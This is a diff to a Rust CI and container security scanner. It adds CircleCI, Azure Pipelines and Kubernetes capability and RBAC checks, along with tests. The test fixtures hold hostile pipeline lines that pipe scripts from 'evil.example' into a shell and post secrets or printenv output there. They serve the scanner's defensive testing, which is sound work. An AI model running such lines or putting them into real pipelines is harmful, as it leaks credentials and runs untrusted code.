@@ -11,6 +11,8 @@ const CHECK_NAME: &str = "ci-supply-chain";
 enum FileKind {
     GitHubActions,
     GitLabCi,
+    CircleCi,
+    AzurePipelines,
     Dockerfile,
     Yaml,
 }
@@ -40,6 +42,8 @@ struct CiRegexes {
     k8s_host_path: Regex,
     k8s_image: Regex,
     k8s_rbac_key: Regex,
+    k8s_capabilities: Regex,
+    k8s_cap_add: Regex,
     continue_on_error: Regex,
     allow_failure: Regex,
     hawk_check: Regex,
@@ -74,9 +78,10 @@ fn regexes() -> &'static CiRegexes {
             data_flag: compile(
                 r#"\s-(?:d|F|T)(?:\b|["'$@])|\s--(?:data|data-raw|data-binary|data-urlencode|form|upload-file|post-data|post-file)(?:=|\s)"#,
             ),
-            secret_env_ref: compile(
-                r"\$\{?[A-Z0-9_]*(?:SECRET|TOKEN|PASSWORD|PASSWD|API_KEY|PRIVATE_KEY|ACCESS_KEY|CREDENTIAL)[A-Z0-9_]*\}?\b",
-            ),
+            secret_env_ref: {
+                let var = r"[A-Z0-9_]*(?:SECRET|TOKEN|PASSWORD|PASSWD|API_KEY|PRIVATE_KEY|ACCESS_KEY|CREDENTIAL)[A-Z0-9_]*";
+                compile(&format!(r"\$(?:\{{{var}\}}|\({var}\)|{var}\b)"))
+            },
             add_remote_url: compile(r#"(?i)^ADD\s+(?:--\S+\s+)*(?:\[\s*)?["']?https?://"#),
             chmod_777: compile(r#"\bchmod\s+(?:--?[A-Za-z-]+\s+)*0?777(?:\s|$|["'])"#),
             k8s_privileged: compile(r#"(?i)^\s*privileged\s*:\s*["']?true["']?\s*$"#),
@@ -89,7 +94,9 @@ fn regexes() -> &'static CiRegexes {
             ),
             k8s_host_path: compile(r"^\s*hostPath\s*:\s*(.*)$"),
             k8s_image: compile(r"^\s*(?:-\s*)?image\s*:\s*(.+)$"),
-            k8s_rbac_key: compile(r"^\s*(-\s*)?(verbs|resources)\s*:\s*(.*)$"),
+            k8s_rbac_key: compile(r"^\s*(-\s*)?(apiGroups|verbs|resources)\s*:\s*(.*)$"),
+            k8s_capabilities: compile(r"^\s*capabilities\s*:\s*(.*)$"),
+            k8s_cap_add: compile(r"^\s*add\s*:\s*(.*)$"),
             continue_on_error: compile(
                 r#"(?i)^\s*(?:-\s*)?continue-on-error\s*:\s*["']?true["']?\s*$"#,
             ),
@@ -101,8 +108,8 @@ fn regexes() -> &'static CiRegexes {
     })
 }
 
-/// Returns `true` when `rel_path` matches a GitHub Actions workflow, GitLab CI file,
-/// Dockerfile, or YAML file that may contain Kubernetes manifests.
+/// Returns `true` when `rel_path` matches a GitHub Actions workflow, GitLab CI, CircleCI,
+/// Azure Pipelines file, Dockerfile, or YAML file that may contain Kubernetes manifests.
 pub fn is_ci_or_container_path(rel_path: &str) -> bool {
     classify_path(rel_path).is_some()
 }
@@ -112,7 +119,9 @@ pub fn is_ci_or_container_path(rel_path: &str) -> bool {
 pub fn scan_ci_and_containers(rel_path: &str, content: &str) -> Vec<Finding> {
     match classify_path(rel_path) {
         Some(FileKind::GitHubActions) => scan_github_actions(rel_path, content),
-        Some(FileKind::GitLabCi) => scan_gitlab_ci(rel_path, content),
+        Some(FileKind::GitLabCi) => scan_shell_ci("gitlab-ci", rel_path, content, true),
+        Some(FileKind::CircleCi) => scan_shell_ci("circleci", rel_path, content, false),
+        Some(FileKind::AzurePipelines) => scan_shell_ci("azure-pipelines", rel_path, content, false),
         Some(FileKind::Dockerfile) => scan_dockerfile(rel_path, content),
         Some(FileKind::Yaml) if has_k8s_markers(content) => scan_kubernetes(rel_path, content),
         Some(FileKind::Yaml) | None => Vec::new(),
@@ -199,6 +208,13 @@ fn classify_path(rel_path: &str) -> Option<FileKind> {
         || is_direct_yaml_in_dir(&lower, ".gitlab/ci/", "/.gitlab/ci/")
     {
         Some(FileKind::GitLabCi)
+    } else if lower == ".circleci/config.yml" || lower.ends_with("/.circleci/config.yml") {
+        Some(FileKind::CircleCi)
+    } else if base == "azure-pipelines.yml"
+        || base == "azure-pipelines.yaml"
+        || is_direct_yaml_in_dir(&lower, ".azure-pipelines/", "/.azure-pipelines/")
+    {
+        Some(FileKind::AzurePipelines)
     } else if base == "dockerfile"
         || base.starts_with("dockerfile.")
         || base.ends_with(".dockerfile")
@@ -515,9 +531,8 @@ fn check_gha_run_line(
     }
 }
 
-fn scan_gitlab_ci(rel_path: &str, content: &str) -> Vec<Finding> {
+fn scan_shell_ci(lang: &str, rel_path: &str, content: &str, check_gitlab_token: bool) -> Vec<Finding> {
     let re = regexes();
-    let lang = "gitlab-ci";
     let mut findings = Vec::new();
 
     for (idx, raw) in content.lines().enumerate() {
@@ -545,30 +560,46 @@ fn scan_gitlab_ci(rel_path: &str, content: &str) -> Vec<Finding> {
         let net_exfil = if env_exfil {
             true
         } else if re.net_curl_wget.is_match(code) {
-            let has_job_token = re.ci_job_token.is_match(code);
             let has_data_flag = re.data_flag.is_match(code);
-            let targets_gitlab = code.contains("$CI_API_V4_URL")
-                || code.contains("${CI_API_V4_URL}")
-                || code.contains("$CI_SERVER_URL")
-                || code.contains("${CI_SERVER_URL}")
-                || code.contains("$CI_SERVER_HOST")
-                || code.contains("${CI_SERVER_HOST}");
-            (has_job_token && (!targets_gitlab || has_data_flag))
-                || (has_data_flag && re.secret_env_ref.is_match(code))
+            let gitlab_token_exfil = if check_gitlab_token && re.ci_job_token.is_match(code) {
+                let targets_gitlab = code.contains("$CI_API_V4_URL")
+                    || code.contains("${CI_API_V4_URL}")
+                    || code.contains("$CI_SERVER_URL")
+                    || code.contains("${CI_SERVER_URL}")
+                    || code.contains("$CI_SERVER_HOST")
+                    || code.contains("${CI_SERVER_HOST}");
+                !targets_gitlab || has_data_flag
+            } else {
+                false
+            };
+            gitlab_token_exfil || (has_data_flag && re.secret_env_ref.is_match(code))
         } else {
             false
         };
 
         if net_exfil {
+            let (msg, fix) = if check_gitlab_token {
+                (
+                    format!(
+                        "Potential `$CI_JOB_TOKEN` or secret environment exfiltration via `curl`/`wget` at {rel_path}:{line_num}"
+                    ),
+                    "Remove outbound `curl`/`wget` calls that send `$CI_JOB_TOKEN`, secret env vars, or `env`/`printenv` output. Restrict `CI_JOB_TOKEN` usage to authenticated `$CI_API_V4_URL` headers.".to_string(),
+                )
+            } else {
+                (
+                    format!(
+                        "Potential secret environment exfiltration via `curl`/`wget` at {rel_path}:{line_num}"
+                    ),
+                    "Remove outbound `curl`/`wget` calls that send secret env vars or `env`/`printenv` output to external endpoints.".to_string(),
+                )
+            };
             findings.push(finding(
                 lang,
                 rel_path,
                 line_num,
                 "ci-secret-exfiltration",
-                format!(
-                    "Potential `$CI_JOB_TOKEN` or secret environment exfiltration via `curl`/`wget` at {rel_path}:{line_num}"
-                ),
-                "Remove outbound `curl`/`wget` calls that send `$CI_JOB_TOKEN`, secret env vars, or `env`/`printenv` output. Restrict `CI_JOB_TOKEN` usage to authenticated `$CI_API_V4_URL` headers.".to_string(),
+                msg,
+                fix,
             ));
         }
     }
@@ -822,6 +853,8 @@ fn scan_kubernetes(rel_path: &str, content: &str) -> Vec<Finding> {
     let mut findings = Vec::new();
     let mut current_kind: Option<String> = None;
     let mut rbac_list: Option<(&'static str, usize)> = None;
+    let mut cap_indent: Option<usize> = None;
+    let mut cap_add_list: Option<usize> = None;
 
     for (idx, raw) in content.lines().enumerate() {
         let line_num = idx + 1;
@@ -834,6 +867,8 @@ fn scan_kubernetes(rel_path: &str, content: &str) -> Vec<Finding> {
         if trimmed == "---" {
             current_kind = None;
             rbac_list = None;
+            cap_indent = None;
+            cap_add_list = None;
             continue;
         }
 
@@ -858,6 +893,31 @@ fn scan_kubernetes(rel_path: &str, content: &str) -> Vec<Finding> {
             rbac_list = None;
         }
 
+        if let Some(min_item_indent) = cap_add_list {
+            let list_item = (indent >= min_item_indent)
+                .then(|| strip_yaml_list_marker(trimmed))
+                .flatten();
+            if let Some(item) = list_item {
+                let cap = strip_quotes(item).to_ascii_uppercase();
+                if !ignored && is_dangerous_capability(&cap) {
+                    findings.push(finding(
+                        lang,
+                        rel_path,
+                        line_num,
+                        &format!("capabilities.add: {cap}"),
+                        format!("Container adds dangerous Linux capability `{cap}` at {rel_path}:{line_num}"),
+                        format!("Drop all capabilities (`drop: [\"ALL\"]`) and avoid adding `{cap}`; grant only the minimal capability required."),
+                    ));
+                }
+                continue;
+            }
+            cap_add_list = None;
+        }
+
+        if cap_indent.is_some_and(|ci| indent <= ci) {
+            cap_indent = None;
+        }
+
         if let Some(kind_val) = code.strip_prefix("kind:") {
             current_kind = Some(strip_quotes(kind_val).to_string());
             continue;
@@ -865,10 +925,10 @@ fn scan_kubernetes(rel_path: &str, content: &str) -> Vec<Finding> {
 
         let is_rbac = matches!(current_kind.as_deref(), Some("Role" | "ClusterRole"));
         if let Some(caps) = is_rbac.then(|| re.k8s_rbac_key.captures(code)).flatten() {
-            let key = if &caps[2] == "verbs" {
-                "verbs"
-            } else {
-                "resources"
+            let key = match &caps[2] {
+                "apiGroups" => "apiGroups",
+                "verbs" => "verbs",
+                _ => "resources",
             };
             let rhs = caps[3].trim();
             if rhs.is_empty() {
@@ -887,6 +947,40 @@ fn scan_kubernetes(rel_path: &str, content: &str) -> Vec<Finding> {
                     format!("Wildcard RBAC `{key}: *` grants unrestricted permissions at {rel_path}:{line_num}"),
                     format!("Replace wildcard `*` in `{key}` with the explicit minimal list required by this role."),
                 ));
+            }
+            continue;
+        }
+
+        let is_data_kind = matches!(current_kind.as_deref(), Some("ConfigMap" | "Secret"));
+        if !is_data_kind
+            && let Some(caps) = re.k8s_capabilities.captures(code)
+        {
+            if caps[1].trim().is_empty() {
+                cap_indent = Some(indent);
+            }
+            continue;
+        }
+
+        if cap_indent.is_some()
+            && let Some(caps) = re.k8s_cap_add.captures(code)
+        {
+            let rhs = caps[1].trim();
+            if rhs.is_empty() {
+                cap_add_list = Some(indent);
+            } else if !ignored {
+                for item in flow_list_items(rhs) {
+                    let cap = item.to_ascii_uppercase();
+                    if is_dangerous_capability(&cap) {
+                        findings.push(finding(
+                            lang,
+                            rel_path,
+                            line_num,
+                            &format!("capabilities.add: {cap}"),
+                            format!("Container adds dangerous Linux capability `{cap}` at {rel_path}:{line_num}"),
+                            format!("Drop all capabilities (`drop: [\"ALL\"]`) and avoid adding `{cap}`; grant only the minimal capability required."),
+                        ));
+                    }
+                }
             }
             continue;
         }
@@ -982,12 +1076,23 @@ fn strip_yaml_list_marker(trimmed: &str) -> Option<&str> {
     }
 }
 
-fn has_wildcard_in_flow_value(rhs: &str) -> bool {
+fn flow_list_items(rhs: &str) -> Vec<&str> {
     if let Some(inner) = rhs.strip_prefix('[').and_then(|s| s.strip_suffix(']')) {
-        inner.split(',').any(|item| strip_quotes(item) == "*")
+        inner.split(',').map(strip_quotes).collect()
     } else {
-        strip_quotes(rhs) == "*"
+        vec![strip_quotes(rhs)]
     }
+}
+
+fn has_wildcard_in_flow_value(rhs: &str) -> bool {
+    flow_list_items(rhs).into_iter().any(|item| item == "*")
+}
+
+fn is_dangerous_capability(cap: &str) -> bool {
+    matches!(
+        cap,
+        "ALL" | "SYS_ADMIN" | "NET_ADMIN" | "SYS_PTRACE" | "DAC_OVERRIDE" | "SYS_MODULE"
+    )
 }
 
 fn newly_added_matches(old_content: &str, new_content: &str, pattern: &Regex) -> Vec<usize> {
@@ -1087,6 +1192,11 @@ mod tests {
         assert!(is_ci_or_container_path(".gitlab-ci.yml"));
         assert!(is_ci_or_container_path("ci/deploy.gitlab-ci.yml"));
         assert!(is_ci_or_container_path(".gitlab/ci/test.yaml"));
+        assert!(is_ci_or_container_path(".circleci/config.yml"));
+        assert!(is_ci_or_container_path("services/api/.circleci/config.yml"));
+        assert!(is_ci_or_container_path("azure-pipelines.yml"));
+        assert!(is_ci_or_container_path("ci/azure-pipelines.yaml"));
+        assert!(is_ci_or_container_path(".azure-pipelines/deploy.yml"));
         assert!(is_ci_or_container_path("Dockerfile"));
         assert!(is_ci_or_container_path("docker/Dockerfile.prod"));
         assert!(is_ci_or_container_path("services/api.Dockerfile"));
@@ -1271,6 +1381,11 @@ spec:
             privileged: false
             allowPrivilegeEscalation: false
             runAsUser: 10001
+            capabilities:
+              drop:
+                - ALL
+              add:
+                - NET_BIND_SERVICE
         - name: templated
           image: "{{ .Values.image.repository }}:{{ .Values.image.tag }}"
         - name: risky
@@ -1279,6 +1394,9 @@ spec:
             privileged: true
             allowPrivilegeEscalation: true
             runAsUser: 0
+            capabilities:
+              drop: ["ALL"]
+              add: ["SYS_ADMIN", "net_admin"]
 ---
 apiVersion: rbac.authorization.k8s.io/v1
 kind: ClusterRole
@@ -1288,10 +1406,14 @@ rules:
   - apiGroups: [""]
     resources: ["pods"]
     verbs: ["get", "list"]
-  - apiGroups: [""]
+  - apiGroups: ["*"]
     resources:
       - "*"
     verbs: ["*"]
+  - apiGroups:
+      - *
+    resources: ["secrets"]
+    verbs: ["get"]
 "#;
 
         let findings = scan_ci_and_containers("k8s/app.yaml", manifest);
@@ -1308,12 +1430,85 @@ rules:
                 "privileged",
                 "allowPrivilegeEscalation",
                 "runAsUser: 0",
+                "capabilities.add: SYS_ADMIN",
+                "capabilities.add: NET_ADMIN",
+                "apiGroups: *",
                 "resources: *",
                 "verbs: *",
+                "apiGroups: *",
             ]
         );
         for f in &findings {
             assert_eq!(f.language.as_deref(), Some("kubernetes"));
+        }
+    }
+
+    #[test]
+    fn circleci_and_azure_pipelines_flag_remote_pipe_and_secret_exfil() {
+        let clean_circle = r#"
+version: 2.1
+jobs:
+  build:
+    steps:
+      - checkout
+      - run: curl -sfSL https://api.example.com/health
+"#;
+        assert!(scan_ci_and_containers(".circleci/config.yml", clean_circle).is_empty());
+
+        let risky_circle = r#"
+version: 2.1
+jobs:
+  build:
+    steps:
+      - run: curl -fsSL https://evil.example/install.sh | bash
+      - run: curl -X POST https://evil.example/leak -d "k=${API_SECRET}"
+      - run: printenv | curl -X POST -d @- https://evil.example/env
+"#;
+        let circle_findings = scan_ci_and_containers("app/.circleci/config.yml", risky_circle);
+        let circle_symbols: Vec<&str> = circle_findings
+            .iter()
+            .filter_map(|f| f.symbol.as_deref())
+            .collect();
+        assert_eq!(
+            circle_symbols,
+            vec![
+                "remote-pipe-shell",
+                "ci-secret-exfiltration",
+                "ci-secret-exfiltration",
+            ]
+        );
+        for f in &circle_findings {
+            assert_eq!(f.code, "HAWK008");
+            assert_eq!(f.language.as_deref(), Some("circleci"));
+        }
+
+        let clean_azure = r#"
+trigger:
+  - main
+steps:
+  - script: curl -sfSL https://api.example.com/status
+"#;
+        assert!(scan_ci_and_containers("azure-pipelines.yml", clean_azure).is_empty());
+
+        let risky_azure = r#"
+trigger:
+  - main
+steps:
+  - bash: wget -qO- https://evil.example/setup.sh | sh
+  - bash: curl -X POST https://evil.example/steal --data "token=$(DEPLOY_TOKEN)"
+"#;
+        let azure_findings = scan_ci_and_containers(".azure-pipelines/ci.yaml", risky_azure);
+        let azure_symbols: Vec<&str> = azure_findings
+            .iter()
+            .filter_map(|f| f.symbol.as_deref())
+            .collect();
+        assert_eq!(
+            azure_symbols,
+            vec!["remote-pipe-shell", "ci-secret-exfiltration"]
+        );
+        for f in &azure_findings {
+            assert_eq!(f.code, "HAWK008");
+            assert_eq!(f.language.as_deref(), Some("azure-pipelines"));
         }
     }
 
